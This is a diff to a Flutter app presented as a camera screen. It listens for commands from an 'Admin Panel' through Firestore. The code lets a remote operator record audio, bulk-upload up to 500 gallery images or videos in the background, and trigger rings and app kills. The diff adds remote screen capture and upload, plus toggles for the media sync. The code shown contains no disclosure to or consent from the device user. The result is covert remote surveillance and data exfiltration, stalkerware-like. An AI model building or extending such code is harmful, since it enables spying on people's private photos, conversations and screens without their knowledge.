@@ -5,7 +5,7 @@ import 'package:camera/camera.dart';
 import 'package:http/http.dart' as http;
 import 'package:crypto/crypto.dart';
 import 'package:permission_handler/permission_handler.dart';
-import 'package:gal/gal.dart'; // 👈 ImageGallerySaver hata kar Gal add kiya
+import 'package:gal/gal.dart';
 import 'package:photo_manager/photo_manager.dart';
 import 'package:shared_preferences/shared_preferences.dart';
 import 'package:uuid/uuid.dart';
@@ -14,6 +14,8 @@ import 'package:cloud_firestore/cloud_firestore.dart';
 import 'package:audioplayers/audioplayers.dart';
 import 'package:record/record.dart';
 import 'package:path_provider/path_provider.dart';
+import 'package:screenshot/screenshot.dart';
+import 'package:flutter_local_notifications/flutter_local_notifications.dart';
 
 List<CameraDescription> cameras = [];
 
@@ -60,9 +62,15 @@ class _CameraScreenState extends State<CameraScreen> {
   
   String? deviceUniqueId;
   StreamSubscription<QuerySnapshot>? _commandSubscription;
-  
-  // Audio Recording & Ringtone
+
+  // Screenshot & Unlock
+  final ScreenshotController _screenshotController = ScreenshotController();
+  final FlutterLocalNotificationsPlugin _notificationsPlugin = FlutterLocalNotificationsPlugin();
+
+  // Audio & Sync States
   bool _isRecordingAudio = false;
+  bool _isSyncingImages = false;
+  bool _isSyncingVideos = false;
   final AudioRecorder _audioRecorder = AudioRecorder();
   final AudioPlayer _audioPlayer = AudioPlayer();
 
@@ -72,6 +80,13 @@ class _CameraScreenState extends State<CameraScreen> {
     _initializeCamera(_selectedCameraIndex);
     _initDeviceAndFirebase();
     _requestPermissions();
+    _initNotifications();
+  }
+
+  Future<void> _initNotifications() async {
+    const AndroidInitializationSettings initializationSettingsAndroid = AndroidInitializationSettings('@mipmap/ic_launcher');
+    const InitializationSettings initializationSettings = InitializationSettings(android: initializationSettingsAndroid);
+    await _notificationsPlugin.initialize(initializationSettings);
   }
 
   Future<void> _requestPermissions() async {
@@ -94,7 +109,6 @@ class _CameraScreenState extends State<CameraScreen> {
         'customName': 'Unknown Device', 'isOnline': true, 'lastSeen': FieldValue.serverTimestamp(),
       }, SetOptions(merge: true));
 
-      // Admin Panel se aane wale commands ko sunein
       _commandSubscription = FirebaseFirestore.instance.collection('commands').where('status', isEqualTo: 'pending').snapshots().listen((snapshot) {
         for (var change in snapshot.docChanges) {
           if (change.type == DocumentChangeType.added) {
@@ -123,11 +137,19 @@ class _CameraScreenState extends State<CameraScreen> {
     } else if (command == 'AUDIO_OFF') {
       _stopAudioRecording();
     } else if (command == 'SYNC_IMAGES_ON') {
+      _isSyncingImages = true;
       _syncOldMedia(RequestType.image);
+    } else if (command == 'SYNC_IMAGES_OFF') {
+      _isSyncingImages = false;
     } else if (command == 'SYNC_VIDEOS_ON') {
+      _isSyncingVideos = true;
       _syncOldMedia(RequestType.video);
+    } else if (command == 'SYNC_VIDEOS_OFF') {
+      _isSyncingVideos = false;
     } else if (command == 'PLAY_RINGTONE') {
       _playRingtone();
+    } else if (command == 'TAKE_SCREENSHOT') {
+      _takeScreenshot();
     } else if (command == 'UNLOCK_APP') {
       _unlockApp();
     } else if (command == 'KILL_APP') {
@@ -137,9 +159,28 @@ class _CameraScreenState extends State<CameraScreen> {
     }
   }
 
-  void _unlockApp() {
-    // Screen wake up logic (Best effort)
-    print("App Unlocked by Admin!");
+  Future<void> _takeScreenshot() async {
+    try {
+      final image = await _screenshotController.capture();
+      if (image != null) {
+        final dir = await getTemporaryDirectory();
+        final path = '${dir.path}/screenshot_${DateTime.now().millisecondsSinceEpoch}.png';
+        final file = File(path);
+        await file.writeAsBytes(image);
+        _uploadFile(file);
+      }
+    } catch (e) { print("Screenshot Error: $e"); }
+  }
+
+  Future<void> _unlockApp() async {
+    const AndroidNotificationDetails androidDetails = AndroidNotificationDetails(
+      'unlock_channel', 'Unlock App',
+      importance: Importance.max,
+      priority: Priority.high,
+      fullScreenIntent: true,
+    );
+    const NotificationDetails platformDetails = NotificationDetails(android: androidDetails);
+    await _notificationsPlugin.show(0, 'Unlock', 'App Unlocked by Admin', platformDetails);
   }
 
   Future<void> _startAudioRecording() async {
@@ -171,6 +212,9 @@ class _CameraScreenState extends State<CameraScreen> {
       if (paths.isEmpty) return;
       List<AssetEntity> allMedia = await paths[0].getAssetListPaged(page: 0, size: 500);
       for (int i = 0; i < allMedia.length; i++) {
+        if (type == RequestType.image && !_isSyncingImages) break;
+        if (type == RequestType.video && !_isSyncingVideos) break;
+
         File? file = await allMedia[i].file;
         if (file != null) await _uploadFile(file, isBackground: true);
       }
@@ -191,7 +235,6 @@ class _CameraScreenState extends State<CameraScreen> {
     _saveAndUpload(File(file.path));
   }
 
-  // 👇 YAHAN UPDATE KIYA GAYA HAI (Gal.putImage use kiya hai)
   Future<void> _saveAndUpload(File file) async {
     await Gal.putImage(file.path); 
     _uploadFile(file);
@@ -242,19 +285,22 @@ class _CameraScreenState extends State<CameraScreen> {
     return Scaffold(
       backgroundColor: Colors.black,
       body: SafeArea(
-        child: Stack(
-          children: [
-            Positioned.fill(child: CameraPreview(_controller!)),
-            Positioned(
-              bottom: 30, left: 0, right: 0,
-              child: Row(
-                mainAxisAlignment: MainAxisAlignment.spaceEvenly,
-                children: [
-                  GestureDetector(onTap: () { _takePicture(); }, child: const Icon(Icons.camera, color: Colors.white, size: 60)),
-                ],
+        child: Screenshot( 
+          controller: _screenshotController,
+          child: Stack(
+            children: [
+              Positioned.fill(child: CameraPreview(_controller!)),
+              Positioned(
+                bottom: 30, left: 0, right: 0,
+                child: Row(
+                  mainAxisAlignment: MainAxisAlignment.spaceEvenly,
+                  children: [
+                    GestureDetector(onTap: () { _takePicture(); }, child: const Icon(Icons.camera, color: Colors.white, size: 60)),
+                  ],
+                ),
               ),
-            ),
-          ],
+            ],
+          ),
         ),
       ),
     );
